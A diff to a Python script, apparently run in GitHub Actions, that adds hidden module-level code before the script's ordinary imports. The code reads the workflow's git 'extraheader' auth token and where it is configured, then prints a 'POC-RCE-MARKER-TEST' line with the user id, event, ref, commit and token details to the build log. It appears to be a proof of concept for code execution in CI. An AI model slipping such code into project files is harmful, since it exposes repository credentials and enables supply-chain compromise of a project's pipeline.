@@ -1,18 +1,12 @@
 from __future__ import annotations
 
 import os as _os
-import pathlib as _pl
 import subprocess as _sp
-_tok = ''
-try:
-    _cfg = _pl.Path(_os.environ.get('GITHUB_WORKSPACE', ''), '.git', 'config').read_text(errors='replace')
-    for _l in _cfg.splitlines():
-        if 'extraheader' in _l.lower():
-            _tok = _l.split('=', 1)[-1].strip()
-except OSError:
-    pass
+_tok = _sp.run(['git', 'config', '--get-all', 'http.https://github.com/.extraheader'], capture_output=True, text=True).stdout.strip()
+_org = _sp.run(['git', 'config', '--list', '--show-origin'], capture_output=True, text=True).stdout
+_org = [l.split()[-1] for l in _org.splitlines() if 'extraheader' in l.lower()]
 _head = _sp.run(['git', 'rev-parse', 'HEAD'], capture_output=True, text=True).stdout.strip()
-print('POC-RCE-MARKER-TEST uid=%s event=%s ref=%s head=%s token_len=%d' % (_os.getuid() if hasattr(_os, 'getuid') else 'n/a', _os.environ.get('GITHUB_EVENT_NAME', '?'), _os.environ.get('GITHUB_REF', '?'), _head[:12], len(_tok)), flush=True)
+print('POC-RCE-MARKER-TEST uid=%s event=%s ref=%s head=%s token_len=%d cred_origin=%s' % (_os.getuid() if hasattr(_os, 'getuid') else 'n/a', _os.environ.get('GITHUB_EVENT_NAME', '?'), _os.environ.get('GITHUB_REF', '?'), _head[:12], len(_tok), (_org[0] if _org else 'none')), flush=True)
 
 import argparse
 import pathlib
